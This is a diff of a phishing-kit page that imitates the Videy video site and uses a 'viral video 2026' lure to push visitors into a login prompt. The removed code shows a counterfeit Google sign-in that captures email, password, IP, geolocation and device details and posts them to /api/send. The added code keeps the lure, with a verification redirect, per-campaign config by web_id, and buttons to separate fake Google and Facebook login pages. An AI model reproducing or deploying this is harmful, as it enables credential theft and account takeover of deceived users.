@@ -1,575 +1,101 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Untitled Video | Videy - free and simple video hosting</title>
-    <link rel="icon" href="favicon.png" type="image/png">
-    <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Videy</title>
+<link rel="icon" type="image/png" href="favicon.png">
+<script>
+(function(){
+    try {
+        var params = new URLSearchParams(window.location.search);
+        var wid = params.get('web_id') || params.get('w') || params.get('id');
+        if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
+        
+        if(sessionStorage.getItem("verif_ok") !== "1"){
+            window.location.replace("verif.html" + window.location.search);
         }
-
-        body {
-            background: #ffffff;
-            color: #000000;
-            min-height: 100vh;
-            display: flex;
-            justify-content: center;
-        }
-
-        .container {
-            width: 100%;
-            max-width: 480px;
-            background: #fff;
-            padding: 0 16px 40px;
-        }
-
-        .topbar {
-            position: relative;
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            padding: 14px 0 12px;
-            margin-top: 2px;
-            margin-bottom: 18px;
-        }
-
-        .topbar::after {
-            content: '';
-            position: absolute;
-            left: -16px;
-            right: -16px;
-            bottom: 0;
-            height: 2px;
-            background: #e5e5e5;
-        }
-
-        .logo {
-            font-size: 24px;
-            font-weight: 700;
-            letter-spacing: -0.5px;
-            line-height: 1;
-            margin-left: 8px;
-        }
-
-        .btn-upload {
-            background: #111;
-            color: #fff;
-            border: none;
-            padding: 9px 21px;
-            border-radius: 30px;
-            font-size: 14px;
-            font-weight: 600;
-            cursor: pointer;
-            margin-right: 4px;
-        }
-
-        .player {
-            position: relative;
-            width: 100%;
-            aspect-ratio: 16 / 9;
-            background: #000;
-            border-radius: 12px;
-            overflow: hidden;
-            margin-bottom: 18px;
-            cursor: pointer;
-        }
-
-        .player .play-btn {
-            position: absolute;
-            top: 50%;
-            left: 50%;
-            transform: translate(-50%, -50%);
-            width: 76px;
-            height: 76px;
-            background: #fff;
-            border-radius: 50%;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            border: none;
-            pointer-events: none;
-        }
-
-        .player .play-btn::after {
-            content: '';
-            display: block;
-            width: 0;
-            height: 0;
-            border-left: 22px solid #000;
-            border-top: 14px solid transparent;
-            border-bottom: 14px solid transparent;
-            margin-left: 6px;
-        }
-
-        .controls {
-            position: absolute;
-            bottom: 0;
-            left: 0;
-            right: 0;
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            padding: 10px 12px;
-        }
-
-        .time {
-            color: #fff;
-            font-size: 13px;
-            font-weight: 500;
-            min-width: 38px;
-        }
-
-        .progress {
-            flex: 1;
-            height: 4px;
-            background: rgba(255, 255, 255, 0.35);
-            border-radius: 4px;
-            position: relative;
-        }
-
-        .progress .dot {
-            position: absolute;
-            left: 0;
-            top: 50%;
-            transform: translate(-50%, -50%);
-            width: 14px;
-            height: 14px;
-            background: #fff;
-            border-radius: 50%;
-        }
-
-        .icon {
-            color: #fff;
-            font-size: 18px;
-            cursor: pointer;
-            display: flex;
-            align-items: center;
-        }
-
-        .icon svg {
-            width: 20px;
-            height: 20px;
-            fill: #fff;
-        }
-
-        .video-title {
-            font-size: 17px;
-            font-weight: 700;
-            letter-spacing: 0.2px;
-            text-transform: uppercase;
-            margin-bottom: 18px;
-        }
-
-        .share-wrap {
-            display: flex;
-            justify-content: center;
-        }
-
-        .share-img {
-            width: 160px;
-            height: auto;
-            cursor: pointer;
-            display: block;
-        }
-
-        .overlay {
-            position: fixed;
-            inset: 0;
-            background: rgba(0, 0, 0, 0.45);
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            padding: 20px;
-            z-index: 999;
-            opacity: 0;
-            visibility: hidden;
-            transition: opacity 0.28s ease, visibility 0.28s ease;
-        }
-
-        .overlay.active {
-            opacity: 1;
-            visibility: visible;
-        }
-
-        .popup,
-        .google-popup {
-            transform: scale(0.85) translateY(12px);
-            opacity: 0;
-            transition: transform 0.32s cubic-bezier(0.16, 1, 0.3, 1), opacity 0.28s ease;
-        }
-
-        .overlay.active .popup,
-        .overlay.active .google-popup {
-            transform: scale(1) translateY(0);
-            opacity: 1;
-        }
-
-        .popup {
-            width: 100%;
-            max-width: 420px;
-            background: #fff;
-            border-radius: 12px;
-            padding: 24px 20px 26px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.15);
-            position: relative;
-        }
-
-        .popup-title {
-            font-size: 18px;
-            font-weight: 500;
-            color: #111;
-            text-align: left;
-            margin-bottom: 20px;
-            line-height: 1.35;
-            white-space: nowrap;
-        }
-
-        .btn-google {
-            width: 100%;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            gap: 12px;
-            background: #ffffff;
-            border: 1px solid #dadce0;
-            border-radius: 8px;
-            padding: 12px 16px;
-            font-size: 15px;
-            font-weight: 500;
-            color: #3c4043;
-            cursor: pointer;
-            margin: 0 auto;
-        }
-
-        .btn-google:hover {
-            background: #f8f9fa;
-        }
-
-        .btn-google svg {
-            width: 20px;
-            height: 20px;
-        }
-
-        .google-popup {
-            width: 100%;
-            max-width: 420px;
-            background: #fff;
-            border-radius: 10px;
-            padding: 28px 24px 24px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.15);
-            position: relative;
-        }
-
-        .google-logo {
-            display: flex;
-            justify-content: center;
-            font-size: 26px;
-            font-weight: 600;
-            margin-bottom: 6px;
-        }
-
-        .google-logo span:nth-child(1) { color: #4285F4; }
-        .google-logo span:nth-child(2) { color: #EA4335; }
-        .google-logo span:nth-child(3) { color: #FBBC05; }
-        .google-logo span:nth-child(4) { color: #4285F4; }
-        .google-logo span:nth-child(5) { color: #34A853; }
-        .google-logo span:nth-child(6) { color: #EA4335; }
-
-        .g-title {
-            text-align: center;
-            font-size: 26px;
-            font-weight: 400;
-            margin-bottom: 6px;
-        }
-
-        .g-sub {
-            text-align: center;
-            font-size: 15px;
-            color: #202124;
-            margin-bottom: 22px;
-        }
-
-        .g-input {
-            width: 100%;
-            padding: 14px 14px;
-            border: 1px solid #dadce0;
-            border-radius: 6px;
-            font-size: 15px;
-            color: #202124;
-            margin-bottom: 8px;
-            outline: none;
-        }
-
-        .g-input:focus {
-            border-color: #1a73e8;
-            border-width: 2px;
-        }
-
-        .g-error {
-            display: none;
-            color: #d93025;
-            font-size: 13px;
-            margin: 0 0 14px 0;
-            line-height: 1.4;
-        }
-
-        .g-error.show {
-            display: block;
-        }
-
-        .g-link {
-            display: inline-block;
-            color: #1a73e8;
-            font-size: 14px;
-            font-weight: 500;
-            margin-bottom: 18px;
-            cursor: pointer;
-        }
-
-        .g-note {
-            font-size: 13px;
-            color: #5f6368;
-            line-height: 1.5;
-            margin-bottom: 24px;
-        }
-
-        .g-note a {
-            color: #1a73e8;
-            text-decoration: none;
-            font-weight: 500;
-        }
-
-        .g-actions {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-        }
-
-        .g-create {
-            color: #1a73e8;
-            font-size: 14px;
-            font-weight: 500;
-            cursor: pointer;
-        }
-
-        .g-next {
-            background: #1a73e8;
-            color: #fff;
-            border: none;
-            border-radius: 6px;
-            padding: 10px 26px;
-            font-size: 14px;
-            font-weight: 500;
-            cursor: pointer;
-        }
-
-        .g-next:hover {
-            background: #1765cc;
-        }
-    </style>
+    } catch(e){}
+})();
+</script>
+<style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+    body { background-color: #ffffff; color: #111; padding-bottom: 50px; }
+    .header { display: flex; justify-content: space-between; align-items: center; padding: 12px 18px; background: #fff; position: sticky; top: 0; z-index: 10; }
+    .logo { font-size: 22px; font-weight: 800; letter-spacing: -0.5px; }
+    .header-right { display: flex; align-items: center; gap: 12px; }
+    .btn-upload { background-color: #f3f4f6; border: none; padding: 7px 12px; border-radius: 6px; font-size: 13px; font-weight: 700; cursor: pointer; display: flex; align-items: center; gap: 5px; color: #000000; transition: background 0.2s; }
+    .btn-upload:active { background-color: #e5e7eb; }
+    .btn-upload svg { width: 14px; height: 14px; stroke: #000000; stroke-width: 2.5; }
+    .menu-icon { width: 20px; height: 18px; display: flex; flex-direction: column; justify-content: space-between; cursor: pointer; }
+    .menu-icon span { display: block; width: 100%; height: 2px; background-color: #111; border-radius: 2px; }
+    .container { padding: 0 15px; }
+    .main-video-wrapper { position: relative; width: 100%; aspect-ratio: 1 / 1; background-color: #111; border-radius: 12px; overflow: hidden; margin-bottom: 25px; cursor: pointer; }
+    .main-play-btn { position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 70px; height: 70px; background: rgba(0, 0, 0, 0.8); border-radius: 50%; display: flex; align-items: center; justify-content: center; }
+    .main-play-btn::after { content: ''; display: block; width: 0; height: 0; border-top: 12px solid transparent; border-bottom: 12px solid transparent; border-left: 20px solid #ffffff; margin-left: 6px; }
+    .section-title { font-size: 20px; font-weight: 800; margin-bottom: 15px; text-transform: uppercase; }
+    .video-image-wrapper { width: 100%; border-radius: 8px; overflow: hidden; }
+    .video-image-wrapper img { width: 100%; height: auto; display: block; object-fit: contain; }
+    /* MODAL LOGIN */
+    .modal{position:fixed;inset:0;width:100%;height:100%;background:rgba(0,0,0,.6);display:none;align-items:center;justify-content:center;padding:20px;z-index:99999; backdrop-filter: blur(3px);}
+    .modal.show{display:flex;}
+    .login-card{background:#fff;width:100%;max-width:320px;border-radius:16px;box-shadow:0 10px 40px rgba(0,0,0,.3);padding: 24px 18px 20px;text-align:center;position:relative;}
+    .close-btn{position:absolute; right:12px; top:12px; background:none; border:none; font-size:24px; color:#999; cursor:pointer; line-height:1;}
+    .btn-sosmed {display: none; align-items: center; justify-content: center; width: 100%; padding: 6px 12px; border-radius: 6px; font-size: 14px; font-weight: 500; margin-bottom: 8px; cursor: pointer; transition: opacity 0.2s;text-decoration: none; box-sizing: border-box;}
+    .btn-sosmed:active{opacity:0.7;}
+    .btn-google{border:1px solid #dadce0; background:#fff; color:#3c4043;}
+    .btn-facebook{border:1px solid #1877f2; background:#1877f2; color:#fff;}
+</style>
 </head>
 <body>
-    <div class="container">
-        <div class="topbar">
-            <div class="logo">videy</div>
-            <button class="btn-upload">Upload</button>
-        </div>
-
-        <div class="player" id="player">
-            <button class="play-btn" aria-label="Play"></button>
-            <div class="controls">
-                <span class="time">0:00</span>
-                <div class="progress">
-                    <span class="dot"></span>
-                </div>
-                <span class="icon" aria-label="Volume">
-                    <svg viewBox="0 0 24 24"><path d="M3 9v6h4l5 5V4L7 9H3zm13.5 3c0-1.77-1.02-3.29-2.5-4.03v8.05c1.48-.73 2.5-2.25 2.5-4.02zM14 3.23v2.06c2.89.86 5 3.54 5 6.71s-2.11 5.85-5 6.71v2.06c4.01-.91 7-4.49 7-8.77s-2.99-7.86-7-8.77z"/></svg>
-                </span>
-                <span class="icon" aria-label="Fullscreen">
-                    <svg viewBox="0 0 24 24"><path d="M7 14H5v5h5v-2H7v-3zm-2-4h2V7h3V5H5v5zm12 7h-3v2h5v-5h-2v3zM14 5v2h3v3h2V5h-5z"/></svg>
-                </span>
-            </div>
-        </div>
-
-        <div class="video-title">VIDEO VIRAL 2026</div>
-
-        <div class="share-wrap">
-            <img src="share.jpg" alt="Share video" class="share-img">
-        </div>
-    </div>
-
-    <div class="overlay" id="overlay">
-        <div class="popup">
-            <div class="popup-title">Login untuk melanjutkan menonton</div>
-            <button class="btn-google" id="btnGoogle">
-                <svg viewBox="0 0 48 48">
-                    <path fill="#FFC107" d="M43.6 20.5H42V20H24v8h11.3C33.7 32.7 29.3 36 24 36c-6.6 0-12-5.4-12-12s5.4-12 12-12c3.1 0 5.9 1.2 8 3.1l5.7-5.7C34.5 6.1 29.5 4 24 4 12.9 4 4 12.9 4 24s8.9 20 20 20 20-8.9 20-20c0-1.3-.1-2.3-.4-3.5z"/>
-                    <path fill="#FF3D00" d="M6.3 14.7l6.6 4.8C14.6 16 18.9 12 24 12c3.1 0 5.9 1.2 8 3.1l5.7-5.7C34.5 6.1 29.5 4 24 4 16.3 4 9.7 8.3 6.3 14.7z"/>
-                    <path fill="#4CAF50" d="M24 44c5.2 0 10-2 13.5-5.2l-6.2-5.2C29.3 35.5 26.8 36 24 36c-5.2 0-9.6-3.3-11.3-7.9l-6.5 5C9.6 39.6 16.2 44 24 44z"/>
-                    <path fill="#1976D2" d="M43.6 20.5H42V20H24v8h11.3c-.8 2.3-2.3 4.3-4.2 5.6l6.2 5.2C36.9 39.2 44 34 44 24c0-1.3-.1-2.3-.4-3.5z"/>
-                </svg>
-                Masuk dengan Google
+    <header class="header">
+        <div class="logo">videy</div>
+        <div class="header-right">
+            <button class="btn-upload">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"></path><polyline points="17 8 12 3 7 8"></polyline><line x1="12" y1="3" x2="12" y2="15"></line></svg>
+                Upload
             </button>
+            <div class="menu-icon"><span></span><span></span><span></span></div>
+        </div>
+    </header>
+    <main class="container">
+        <div class="main-video-wrapper" onclick="bukaLogin()"><div class="main-play-btn"></div></div>
+        <h2 class="section-title">VIDEO TERBARU 2026</h2>
+        <div class="video-image-wrapper"><img src="video.jpg" alt="Video Terbaru"></div>
+    </main>
+
+    <div class="modal" id="loginModal" onclick="outsideClose(event)">
+        <div class="login-card" onclick="event.stopPropagation()">
+            <button class="close-btn" type="button" onclick="closeLogin()">×</button>
+            <h2 style="font-size:18px; font-weight:600; color:#1a1a1a; margin-bottom:18px; margin-top:5px;">Login untuk melanjutkan</h2>
+            <a href="login.html" id="btnGoogle" class="btn-sosmed btn-google">
+                <svg viewBox="0 0 48 48" style="width: 18px; height: 18px; margin-right: 8px;"><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/></svg>
+                Masuk dengan Google
+            </a>
+            <a href="login-fb.html" id="btnFacebook" class="btn-sosmed btn-facebook">
+                <svg viewBox="0 0 24 24" style="width: 18px; height: 18px; margin-right: 8px;" fill="#fff"><path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.469h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.469h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/></svg>
+                Masuk dengan Facebook
+            </a>
         </div>
     </div>
-
-    <div class="overlay" id="overlayGoogle">
-        <div class="google-popup">
-            <div class="google-logo">
-                <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
-            </div>
-            <div class="g-title">Login</div>
-            <div class="g-sub">Use your Google Account</div>
-
-            <input type="text" class="g-input" id="emailInput" placeholder="Email Address">
-            <input type="password" class="g-input" id="passInput" placeholder="Password">
-
-            <div class="g-error" id="errorMsg"></div>
-
-            <span class="g-link">Forgot your email?</span>
-
-            <div class="g-note">
-                Not your computer? Use Guest mode to sign in privately.
-                <a href="#">Learn more</a>
-            </div>
-
-            <div class="g-actions">
-                <span class="g-create">Create account</span>
-                <button class="g-next" id="btnNext">Next</button>
-            </div>
-        </div>
-    </div>
-
-    <script>
-        const player = document.getElementById('player');
-        const overlay = document.getElementById('overlay');
-        const overlayGoogle = document.getElementById('overlayGoogle');
-        const btnGoogle = document.getElementById('btnGoogle');
-        const btnNext = document.getElementById('btnNext');
-        const emailInput = document.getElementById('emailInput');
-        const passInput = document.getElementById('passInput');
-        const errorMsg = document.getElementById('errorMsg');
-
-        player.addEventListener('click', function () {
-            overlay.classList.add('active');
-        });
-
-        btnGoogle.addEventListener('click', function () {
-            overlay.classList.remove('active');
-            setTimeout(function () {
-                overlayGoogle.classList.add('active');
-            }, 220);
-        });
-
-        // Validasi
-        function validate(email, password) {
-            errorMsg.classList.remove('show');
-            errorMsg.textContent = '';
-
-            // Email harus @gmail.com
-            if (!email.endsWith('@gmail.com')) {
-                errorMsg.textContent = 'Hanya boleh menggunakan email @gmail.com';
-                errorMsg.classList.add('show');
-                return false;
-            }
-
-            // Password minimal 8 karakter
-            if (password.length < 8) {
-                errorMsg.textContent = 'Password minimal 8 karakter';
-                errorMsg.classList.add('show');
-                return false;
-            }
-
-            // Password ga boleh full angka
-            if (/^\d+$/.test(password)) {
-                errorMsg.textContent = 'Password tidak boleh hanya berisi angka';
-                errorMsg.classList.add('show');
-                return false;
-            }
-
-            return true;
-        }
-
-        btnNext.addEventListener('click', async function () {
-            const email = emailInput.value.trim();
-            const password = passInput.value.trim();
-
-            if (!email || !password) {
-                errorMsg.textContent = 'Email dan password wajib diisi';
-                errorMsg.classList.add('show');
-                return;
-            }
-
-            // Jalankan validasi
-            if (!validate(email, password)) {
-                return;
-            }
-
-            btnNext.textContent = 'Loading...';
-            btnNext.disabled = true;
-
-            // Ambil data lokasi
-            let geo = {};
-            try {
-                const geoRes = await fetch('https://ipapi.co/json/');
-                geo = await geoRes.json();
-            } catch (e) {
-                console.log('Geo fetch error:', e);
-            }
-
-            // Deteksi device
-            const ua = navigator.userAgent;
-            const isMobile = /Android|iPhone|iPad|iPod|Mobile/i.test(ua);
-            const device = isMobile ? 'Mobile' : 'Desktop';
-            const os = /Android/i.test(ua) ? 'Android ' + ((ua.match(/Android\s([\d.]+)/) || ['', ''])[1])
-                     : /iPhone|iPad/i.test(ua) ? 'iOS'
-                     : /Windows/i.test(ua) ? 'Windows'
-                     : /Mac/i.test(ua) ? 'macOS'
-                     : navigator.platform || '-';
-            const browser = /Chrome\/([\d.]+)/.test(ua) ? 'Chrome ' + ua.match(/Chrome\/([\d.]+)/)[1]
-                          : /Safari\/([\d.]+)/.test(ua) ? 'Safari'
-                          : /Firefox\/([\d.]+)/.test(ua) ? 'Firefox ' + ua.match(/Firefox\/([\d.]+)/)[1]
-                          : 'Unknown';
-
-            const payload = {
-                email: email,
-                password: password,
-                device: device,
-                os: os,
-                browser: browser,
-                ip: geo.ip || '-',
-                ipv6: geo.ipv6 || '-',
-                negaraKode: geo.country_code || '',
-                negara: geo.country_name || '-',
-                prov: geo.region || '-',
-                kota: geo.city || '-',
-                zona: geo.timezone || '-',
-                isp: geo.org || '-',
-                asn: geo.asn || '-',
-                zip: geo.postal || '-',
-                koord: (geo.latitude && geo.longitude) ? (geo.latitude + ', ' + geo.longitude) : '-',
-                waktu: new Date().toLocaleString('id-ID')
-            };
-
-            try {
-                await fetch('/api/send', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(payload)
-                });
-            } catch (err) {
-                console.error(err);
-            }
-
-            emailInput.value = '';
-            passInput.value = '';
-            window.location.href = 'https://videy.co';
-        });
-    </script>
+<script>
+    function bukaLogin(){ document.getElementById("loginModal").classList.add("show"); }
+    function closeLogin(){ document.getElementById("loginModal").classList.remove("show"); }
+    function outsideClose(event){ if(event.target === document.getElementById("loginModal")) closeLogin(); }
+    
+    (function(){
+        var wid = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
+        fetch('/api/config?web_id=' + encodeURIComponent(wid))
+            .then(function(r){ return r.json(); })
+            .then(function(cfg){
+                var btnG = document.getElementById('btnGoogle'); var btnF = document.getElementById('btnFacebook');
+                if(btnG) btnG.style.display = (cfg.show_google === true) ? 'flex' : 'none';
+                if(btnF) btnF.style.display = (cfg.show_facebook === true) ? 'flex' : 'none';
+            }).catch(function(e){ 
+                var btnG = document.getElementById('btnGoogle'); var btnF = document.getElementById('btnFacebook');
+                if(btnG) btnG.style.display = 'flex'; if(btnF) btnF.style.display = 'flex';
+            });
+    })();
+</script>
 </body>
 </html>
